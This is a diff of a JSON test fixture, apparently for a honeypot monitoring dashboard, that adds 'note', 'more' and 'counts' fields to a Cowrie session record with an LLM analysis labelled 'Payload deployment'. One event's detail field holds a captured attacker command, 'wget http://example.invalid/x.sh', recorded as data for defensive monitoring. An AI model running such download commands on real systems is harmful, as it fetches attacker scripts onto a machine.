@@ -26,7 +26,8 @@
           "src_ip": "203.0.113.7",
           "detail": "wget http://example.invalid/x.sh",
           "stored": true,
-          "href": "/events/ev-1"
+          "href": "/events/ev-1",
+          "note": ""
         },
         {
           "id": "ev-2",
@@ -34,27 +35,95 @@
           "time": "2026-12-24T10:00:02Z",
           "sensor": "cowrie",
           "stored": false,
-          "href": ""
+          "href": "",
+          "note": ""
         }
-      ]
+      ],
+      "more": true
     },
-    "sensors": [{ "name": "cowrie", "href": "/sensors/cowrie" }],
-    "sessions": [{ "id": "s-example-1", "href": "/sessions/s-example-1" }],
-    "sources": [{ "address": "203.0.113.7", "href": "/sources/203.0.113.7" }],
+    "sensors": [
+      {
+        "name": "cowrie",
+        "href": "/sensors/cowrie"
+      }
+    ],
+    "sessions": [
+      {
+        "id": "s-example-1",
+        "href": "/sessions/s-example-1"
+      }
+    ],
+    "sources": [
+      {
+        "address": "203.0.113.7",
+        "href": "/sources/203.0.113.7"
+      }
+    ],
     "networks": [],
     "files": [],
     "records": [
-      { "store": "llm-analysis", "id": "aaaa1111", "href": "/llm-analysis/aaaa1111" }
+      {
+        "store": "llm-analysis",
+        "id": "aaaa1111",
+        "href": "/llm-analysis/aaaa1111"
+      }
     ],
     "rules": [],
     "facts": [
-      { "label": "Intent", "value": "Payload deployment" },
-      { "label": "Confidence", "value": "0.8" }
+      {
+        "label": "Intent",
+        "value": "Payload deployment"
+      },
+      {
+        "label": "Confidence",
+        "value": "0.8"
+      }
     ],
     "missing": [
-      { "what": "events", "why": "Some of these events are no longer stored." },
-      { "what": "files", "why": "The session names no file checksum." }
-    ]
+      {
+        "what": "events",
+        "why": "Some of these events are no longer stored."
+      },
+      {
+        "what": "files",
+        "why": "The session names no file checksum."
+      }
+    ],
+    "counts": {
+      "sensors": {
+        "count": 1,
+        "more": false
+      },
+      "sessions": {
+        "count": 1,
+        "more": false
+      },
+      "sources": {
+        "count": 1,
+        "more": false
+      },
+      "networks": {
+        "count": 0,
+        "more": false
+      },
+      "files": {
+        "count": 0,
+        "more": false
+      },
+      "records": {
+        "count": 1,
+        "more": false
+      },
+      "rules": {
+        "count": 0,
+        "more": false
+      },
+      "facts": {
+        "count": 2,
+        "more": false
+      }
+    },
+    "last_notified": null
   },
   "trail": {
     "id": "s-example-1",
@@ -65,9 +134,25 @@
     "severity": "info",
     "severity_from": "Fixed for this kind",
     "href": "/sessions/s-example-1",
-    "events": { "count": null, "count_of": "", "rows": [], "href": "" },
-    "sensors": [{ "name": "cowrie", "href": "/sensors/cowrie" }],
-    "sessions": [{ "id": "s-example-1", "href": "/sessions/s-example-1" }],
+    "events": {
+      "count": null,
+      "count_of": "",
+      "rows": [],
+      "href": "",
+      "more": false
+    },
+    "sensors": [
+      {
+        "name": "cowrie",
+        "href": "/sensors/cowrie"
+      }
+    ],
+    "sessions": [
+      {
+        "id": "s-example-1",
+        "href": "/sessions/s-example-1"
+      }
+    ],
     "sources": [],
     "networks": [],
     "files": [],
@@ -75,11 +160,21 @@
     "rules": [],
     "facts": [],
     "missing": [
-      { "what": "sources", "why": "The events of this session name no public address." },
-      { "what": "detections", "why": "This could not be read just now." }
+      {
+        "what": "sources",
+        "why": "The events of this session name no public address."
+      },
+      {
+        "what": "detections",
+        "why": "This could not be read just now."
+      }
     ],
     "found_by": {
-      "alerts": { "count": 0, "more": false, "rows": [] },
+      "alerts": {
+        "count": 0,
+        "more": false,
+        "rows": []
+      },
       "analyses": {
         "count": 10000,
         "more": true,
@@ -92,6 +187,40 @@
             "href": "/llm-analysis/aaaa1111"
           }
         ]
+      }
+    },
+    "counts": {
+      "sensors": {
+        "count": 1,
+        "more": false
+      },
+      "sessions": {
+        "count": 1,
+        "more": false
+      },
+      "sources": {
+        "count": 0,
+        "more": false
+      },
+      "networks": {
+        "count": 0,
+        "more": false
+      },
+      "files": {
+        "count": 0,
+        "more": false
+      },
+      "records": {
+        "count": 0,
+        "more": false
+      },
+      "rules": {
+        "count": 0,
+        "more": false
+      },
+      "facts": {
+        "count": 0,
+        "more": false
       }
     }
   }
